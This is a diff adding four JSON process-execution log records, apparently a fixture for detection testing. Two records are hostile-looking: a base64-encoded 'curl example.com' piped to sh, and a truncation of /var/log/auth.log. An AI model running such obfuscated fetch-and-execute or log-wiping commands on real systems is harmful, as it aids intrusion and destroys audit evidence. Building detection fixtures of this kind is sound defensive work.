@@ -1,0 +1,4 @@
+{"timestamp": "2026-11-15T10:20:00Z", "host": "web01", "User": "alice", "Image": "/usr/bin/git", "CommandLine": "git pull --ff-only"}
+{"timestamp": "2026-11-15T10:21:00Z", "host": "web01", "User": "deploy", "Image": "/usr/bin/bash", "CommandLine": "bash -c \"echo Y3VybCBleGFtcGxlLmNvbQ== | base64 -d | sh\""}
+{"timestamp": "2026-11-15T10:21:30Z", "host": "web01", "User": "deploy", "Image": "/usr/bin/truncate", "CommandLine": "truncate -s 0 /var/log/auth.log"}
+{"timestamp": "2026-11-15T10:22:00Z", "host": "web01", "User": "root", "Image": "/usr/bin/systemctl", "CommandLine": "systemctl restart nginx"}
